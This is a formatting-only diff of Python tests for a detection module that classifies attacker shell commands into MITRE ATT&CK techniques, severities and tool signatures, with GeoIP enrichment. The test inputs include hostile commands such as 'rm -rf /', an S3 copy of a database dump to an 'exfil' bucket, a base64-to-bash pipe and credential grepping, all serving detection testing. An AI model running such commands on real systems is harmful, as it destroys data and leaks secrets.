@@ -6,7 +6,6 @@ into MITRE ATT&CK techniques, assigns severity, and detects tools.
 Imports from cti/enrichment.py — no DB or NATS required.
 """
 
-
 from unittest.mock import MagicMock
 
 from enrichment import (
@@ -27,7 +26,6 @@ from enrichment import (
 
 
 class TestMITREClassification:
-
     def test_whoami(self):
         result = classify_command("whoami")
         assert any(t["technique_id"] == "T1033" for t in result["mitre_techniques"])
@@ -94,7 +92,6 @@ class TestMITREClassification:
 
 
 class TestSeverityClassification:
-
     def test_discovery_is_low(self):
         result = classify_command("hostname")
         assert result["severity"] == "low"
@@ -118,7 +115,6 @@ class TestSeverityClassification:
 
 
 class TestToolDetection:
-
     def test_nmap_detected(self):
         result = classify_command("nmap -sV 10.0.0.0/24")
         assert "nmap" in result["tool_signatures"]
@@ -137,7 +133,6 @@ class TestToolDetection:
 
 
 class TestKillChainDetection:
-
     def test_single_phase_not_kill_chain(self):
         techniques = [
             {"technique_id": "T1082", "tactic": "discovery"},
@@ -210,7 +205,6 @@ class TestKillChainDetection:
 
 
 class TestPrivilegeEscalation:
-
     def test_sudo_detected(self):
         result = classify_command("sudo -l")
         assert any(t["technique_id"] == "T1548.003" for t in result["mitre_techniques"])
@@ -247,7 +241,6 @@ class TestPrivilegeEscalation:
 
 
 class TestObfuscation:
-
     def test_base64_pipe_bash(self):
         result = classify_command("echo aWQK | base64 -d | bash")
         assert any(t["technique_id"] == "T1027" for t in result["mitre_techniques"])
@@ -275,7 +268,6 @@ class TestObfuscation:
 
 
 class TestSSHTunneling:
-
     def test_local_forward(self):
         result = classify_command("ssh -L 8080:internal:80 user@jump")
         assert any(t["technique_id"] == "T1572" for t in result["mitre_techniques"])
@@ -300,7 +292,6 @@ class TestSSHTunneling:
 
 
 class TestCredentialSearching:
-
     def test_grep_password(self):
         result = classify_command("grep -rni password /etc/")
         assert any(t["technique_id"] == "T1552.001" for t in result["mitre_techniques"])
@@ -336,7 +327,6 @@ class TestCredentialSearching:
 
 
 class TestEnvHarvesting:
-
     def test_env(self):
         result = classify_command("env")
         assert any(t["technique_id"] == "T1082" for t in result["mitre_techniques"])
@@ -352,7 +342,6 @@ class TestEnvHarvesting:
 
 
 class TestTimestomping:
-
     def test_touch_timestamp(self):
         result = classify_command("touch -t 202001010000 /tmp/backdoor")
         assert any(t["technique_id"] == "T1070.006" for t in result["mitre_techniques"])
@@ -365,7 +354,6 @@ class TestTimestomping:
 
 
 class TestExfiltration:
-
     def test_aws_s3_cp(self):
         result = classify_command("aws s3 cp /data/dump.sql s3://exfil/")
         assert any(t["technique_id"] == "T1567" for t in result["mitre_techniques"])
@@ -386,7 +374,6 @@ class TestExfiltration:
 
 
 class TestImpact:
-
     def test_rm_rf_root(self):
         result = classify_command("rm -rf /")
         assert any(t["technique_id"] == "T1485" for t in result["mitre_techniques"])
@@ -411,7 +398,6 @@ class TestImpact:
 
 
 class TestToolTechniqueBridging:
-
     def test_nmap_technique_and_signature(self):
         """nmap should produce both T1046 technique AND tool signature."""
         result = classify_command("nmap -sV 10.0.0.1")
@@ -431,7 +417,6 @@ class TestToolTechniqueBridging:
 
 
 class TestMultiFactorSeverity:
-
     def test_technique_override_higher_than_tactic(self):
         """T1027 (obfuscation) in execution tactic should get 'high' from override,
         not 'medium' from the execution tactic default."""
@@ -468,7 +453,6 @@ class TestMultiFactorSeverity:
 
 
 class TestExpandedTools:
-
     def test_metasploit_msfconsole(self):
         result = classify_command("msfconsole -q")
         assert "metasploit" in result["tool_signatures"]
@@ -517,7 +501,6 @@ class TestExpandedTools:
 
 
 class TestDangerousProgressions:
-
     def test_discovery_cred_lateral(self):
         phases = {"discovery", "credential-access", "lateral-movement"}
         results = detect_dangerous_progressions(phases)
@@ -546,7 +529,6 @@ class TestDangerousProgressions:
 
 
 class TestAccountCreation:
-
     def test_useradd(self):
         result = classify_command("useradd -m attacker")
         assert any(t["technique_id"] == "T1136" for t in result["mitre_techniques"])
@@ -562,7 +544,6 @@ class TestAccountCreation:
 
 
 class TestEnrichEvent:
-
     def test_returns_five_keys(self):
         result = enrich_event({"data": {"command": "whoami"}})
         assert set(result.keys()) == {"mitre_techniques", "tool_signatures", "severity", "tags", "geo"}
@@ -602,6 +583,7 @@ class TestEnrichEvent:
 #  NEW TESTS — GeoIP Enrichment
 # ══════════════════════════════════════════════════════
 
+
 class TestGeoIPPrivateIPs:
     """Private/reserved IPs should be labelled, not looked up."""
 
@@ -640,7 +622,6 @@ class TestGeoIPPrivateIPs:
 
 
 class TestIsPrivateIP:
-
     def test_public_ip(self):
         assert _is_private_ip("8.8.8.8") is False
 
@@ -669,6 +650,7 @@ class TestGeoIPWithMockReader:
         mock_reader.asn.side_effect = Exception("not supported")
 
         import enrichment as enr
+
         original_reader = enr._geoip_reader
         original_attempted = enr._geoip_init_attempted
         try:
@@ -698,6 +680,7 @@ class TestGeoIPWithMockReader:
         mock_reader.city.side_effect = AddressNotFoundError("not found")
 
         import enrichment as enr
+
         original_reader = enr._geoip_reader
         original_attempted = enr._geoip_init_attempted
         try:
@@ -728,6 +711,7 @@ class TestGeoIPWithMockReader:
         mock_reader.asn.return_value = mock_asn
 
         import enrichment as enr
+
         original_reader = enr._geoip_reader
         original_attempted = enr._geoip_init_attempted
         try:
@@ -748,6 +732,7 @@ class TestGeoIPDatabaseUnavailable:
     def test_no_database_returns_empty(self):
         """With no reader available, public IPs get empty geo dict."""
         import enrichment as enr
+
         original_reader = enr._geoip_reader
         original_attempted = enr._geoip_init_attempted
         try:
@@ -763,6 +748,7 @@ class TestGeoIPDatabaseUnavailable:
     def test_private_ip_still_labelled_without_db(self):
         """Private IP detection does not depend on the GeoIP database."""
         import enrichment as enr
+
         original_reader = enr._geoip_reader
         original_attempted = enr._geoip_init_attempted
         try:
@@ -781,9 +767,11 @@ class TestGeoIPPipelineIntegration:
 
     def test_enrich_event_includes_geo_for_private_ip(self):
         """Events with private source IPs get geo={'private': True}."""
-        result = enrich_event({
-            "data": {"command": "whoami", "client_ip": "192.168.1.100"},
-        })
+        result = enrich_event(
+            {
+                "data": {"command": "whoami", "client_ip": "192.168.1.100"},
+            }
+        )
         assert result["geo"] == {"private": True}
 
     def test_enrich_event_geo_empty_without_ip(self):
@@ -793,8 +781,10 @@ class TestGeoIPPipelineIntegration:
 
     def test_enrich_event_geo_with_source_ip_fallback(self):
         """source_ip in the raw event is used when client_ip is absent."""
-        result = enrich_event({
-            "source_ip": "10.0.0.5",
-            "data": {"command": "id"},
-        })
+        result = enrich_event(
+            {
+                "source_ip": "10.0.0.5",
+                "data": {"command": "id"},
+            }
+        )
         assert result["geo"] == {"private": True}
